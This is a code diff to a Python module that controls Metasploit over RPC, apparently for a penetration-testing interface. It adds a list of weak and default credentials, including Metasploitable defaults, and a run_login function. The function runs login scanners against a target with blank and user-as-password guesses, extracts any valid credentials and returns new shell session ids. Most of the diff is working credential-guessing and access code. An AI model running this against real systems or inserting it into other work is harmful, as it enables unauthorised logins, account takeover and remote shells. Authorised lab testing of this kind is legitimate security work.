@@ -8,6 +8,7 @@ the interface instead of firing a one-shot command that dies immediately.
 from __future__ import annotations
 
 import os
+import re
 import time
 import urllib.request
 import urllib.error
@@ -267,3 +268,119 @@ def session_kill(sid):
         return True
     except Exception:
         return False
+
+
+# ---- weak-credential testing (login scanners) ----
+# A small, curated list of common weak and default credentials, "user password" per line.
+# Kept short on purpose: this step is loud, so it tries a handful of well-known defaults
+# rather than a full brute force. BLANK_PASSWORDS also tries each user with no password.
+WEAK_CREDENTIALS = [
+    "msfadmin msfadmin",
+    "user user",
+    "root root",
+    "root toor",
+    "root password",
+    "root msfadmin",
+    "admin admin",
+    "admin password",
+    "postgres postgres",
+    "service service",
+    "tomcat tomcat",
+    "guest guest",
+    "sys batch",
+    "klog 123456789",
+    "mysql mysql",
+]
+
+_CREDS_PATH = "/tmp/prowl_userpass.txt"
+_SUCCESS_RE = re.compile(r"[Ss]uccess(?:ful)?:?\s*'?([^'\s]+):([^'\s]*)'?")
+
+
+def _console_run(commands, wait=90):
+    """Run a block of console commands in a fresh Metasploit console over RPC and return
+    the full text output. Used for modules whose results are printed rather than returned
+    as a session (the login scanners)."""
+    cid = None
+    try:
+        created = _call("console.create")
+        cid = created.get("id") if isinstance(created, dict) else None
+        if cid is None:
+            return ""
+        _call("console.write", cid, commands if commands.endswith("\n") else commands + "\n")
+        out, idle = "", 0
+        end = time.time() + wait
+        while time.time() < end:
+            time.sleep(1.0)
+            r = _call("console.read", cid)
+            data = r.get("data", "") if isinstance(r, dict) else ""
+            busy = r.get("busy", False) if isinstance(r, dict) else False
+            if data:
+                out += data
+                idle = 0
+            else:
+                idle += 1
+            # Finished once the console is idle and has gone quiet for a couple of reads.
+            if not busy and idle >= 2:
+                break
+        return out
+    except Exception as e:
+        return f"[console error: {e}]"
+    finally:
+        if cid is not None:
+            try:
+                _call("console.destroy", cid)
+            except Exception:
+                pass
+
+
+def run_login(module, rhost, rport="", wait=90):
+    """Run a Metasploit login scanner against the target with the built-in weak-credential
+    list and report any valid credentials found. Some scanners (SSH, Telnet) also open a
+    session on success; that session id is returned so the interface can open a shell on it.
+    Returns {creds: [[user, pass], ...], session_id, session_type, output}."""
+    mtype, _, refname = module.partition("/")
+    if not mtype or not refname:
+        return {"creds": [], "output": "Bad module name."}
+    try:
+        with open(_CREDS_PATH, "w", encoding="utf-8") as f:
+            f.write("\n".join(WEAK_CREDENTIALS) + "\n")
+    except Exception as e:
+        return {"creds": [], "output": f"Could not write credential list: {e}"}
+    try:
+        before = set((_call("session.list") or {}).keys())
+    except Exception:
+        before = set()
+    cmds = [f"use {module}", f"set RHOSTS {rhost}"]
+    if rport:
+        cmds.append(f"set RPORT {rport}")
+    cmds += [
+        f"set USERPASS_FILE {_CREDS_PATH}",
+        "set BLANK_PASSWORDS true",
+        "set USER_AS_PASS true",
+        "set STOP_ON_SUCCESS false",
+        "set VERBOSE false",
+        "set CreateSession true",
+        "run",
+    ]
+    out = _console_run("\n".join(cmds), wait=wait)
+    creds = []
+    for line in out.splitlines():
+        if "success" not in line.lower():
+            continue
+        m = _SUCCESS_RE.search(line)
+        if m:
+            pair = [m.group(1), m.group(2)]
+            if pair not in creds:
+                creds.append(pair)
+    session_id, session_type = None, ""
+    try:
+        cur = _call("session.list") or {}
+        new = set(cur.keys()) - before
+        if new:
+            sid = sorted(new, key=lambda x: str(x))[0]
+            s = cur.get(sid, {}) if isinstance(cur, dict) else {}
+            session_id, session_type = str(sid), s.get("type", "")
+    except Exception:
+        pass
+    return {"creds": creds, "session_id": session_id,
+            "session_type": session_type, "output": out}
